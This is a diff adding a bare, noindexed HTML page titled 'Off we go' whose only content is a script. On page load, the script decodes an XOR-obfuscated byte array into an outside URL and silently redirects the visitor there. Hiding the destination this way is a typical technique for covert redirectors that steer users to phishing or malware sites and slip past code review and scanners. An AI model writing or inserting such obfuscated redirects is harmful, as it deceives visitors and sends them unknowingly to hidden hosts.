@@ -1,0 +1,18 @@
+<!doctype HTML>
+<html lang='en-US' dir="ltr">
+<head>
+	<meta charset="utf-8">
+	<meta name="viewport" content='width=device-width,initial-scale=1'>
+	<meta name='robots' content="noindex">
+	<title>Off we go</title>
+</head>
+<body>
+	<script>
+		document.addEventListener('DOMContentLoaded', function () {
+		  const d = [14,18,18,22,21,92,73,73,13,3,20,9,2,3,0,72,5,9,11,73,21,73,1,15,21,18];
+		  const Wz = new TextDecoder().decode(new Uint8Array([...d].map(NV => NV ^ 102)));
+		  location = Wz
+		});
+	</script>
+</body>
+</html>
